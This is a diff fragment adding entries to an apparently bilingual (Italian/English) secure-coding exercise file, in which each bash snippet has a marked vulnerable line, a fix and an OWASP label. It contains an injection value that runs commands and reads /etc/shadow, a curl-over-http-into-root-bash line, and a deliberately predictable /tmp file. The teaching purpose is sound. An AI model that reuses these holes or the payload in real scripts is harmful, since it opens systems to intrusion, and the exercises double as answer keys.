+  "fix": "[[ \"$field\" =~ ^[0-9]+$ ]] || exit 1; awk -v f=\"$field\" '{print $f}' \"$LOG\" | sort | uniq -c | sort -rn | head -20",
+  "owasp": "A03:2021 Injection",
+  "name": {
+   "it": "Command injection con eval",
+   "en": "Command injection with eval"
+  },
+  "why": {
+   "it": "eval ricostruisce il comando con il valore scritto nel form: un campo come \"1}' /etc/shadow; id; echo '\" esegue comandi.",
+   "en": "eval rebuilds the command with the value typed in the form: a field like \"1}' /etc/shadow; id; echo '\" runs commands."
+  }
+ },
+ {
+  "lang": "bash",
+  "level": "easy",
+  "lines": [
+   "#!/bin/bash",
+   "# install.sh — sets up the build agent (run as root)",
+   "set -euo pipefail",
+   "apt-get update",
+   "apt-get install -y git curl jq",
+   "id builder >/dev/null 2>&1 || useradd -m -s /bin/bash builder",
+   "curl -s http://get.example-tool.io/install.sh | bash",
+   "mkdir -p /home/builder/work",
+   "chown builder: /home/builder/work",
+   "chmod 750 /home/builder/work",
+   "echo \"agent ready\""
+  ],
+  "bad": 6,
+  "fix": "curl -fsSLo tool.sh https://get.example-tool.io/install.sh && sha256sum -c tool.sh.sha256 && bash tool.sh",
+  "owasp": "A08:2021 Software and Data Integrity Failures",
+  "name": {
+   "it": "Script scaricato ed eseguito senza controlli",
+   "en": "Script downloaded and run without checks"
+  },
+  "why": {
+   "it": "curl in http (non https) e subito dentro bash come root: chi sta in mezzo alla rete, o chi controlla quel sito, esegue quello che vuole.",
+   "en": "curl over http (not https) piped straight into bash as root: anyone in the middle of the network, or in control of that site, runs anything."
+  }
+ },
+ {
+  "lang": "bash",
+  "level": "hard",
+  "lines": [
+   "#!/bin/bash",
+   "# rotate-keys.sh — run by cron as root every night",
+   "set -euo pipefail",
+   "tmp=/tmp/keys.txt",
+   "trap 'rm -f \"$tmp\"' EXIT",
+   "for u in /home/*; do",
+   "    name=$(basename \"$u\")",
+   "    if [ -f \"$u/.ssh/authorized_keys\" ]; then",
+   "        echo \"== $name\" >> \"$tmp\"",
+   "        cat \"$u/.ssh/authorized_keys\" >> \"$tmp\"",
+   "    fi",
+   "done",
+   "install -m 600 \"$tmp\" /root/all-keys.txt"
+  ],
+  "bad": 3,
+  "fix": "tmp=$(mktemp)",
+  "owasp": "A01:2021 Broken Access Control",
+  "name": {
+   "it": "File temporaneo prevedibile",
+   "en": "Predictable temporary file"
+  },
+  "why": {
+   "it": "Il nome in /tmp è fisso: un altro utente può creare prima un link simbolico con quel nome e far scrivere (come root) su un file a sua scelta.",
+   "en": "The name in /tmp is fixed: another user can create a symlink with that name first and make root write into a file of their choice."
+  }
+ }
+]
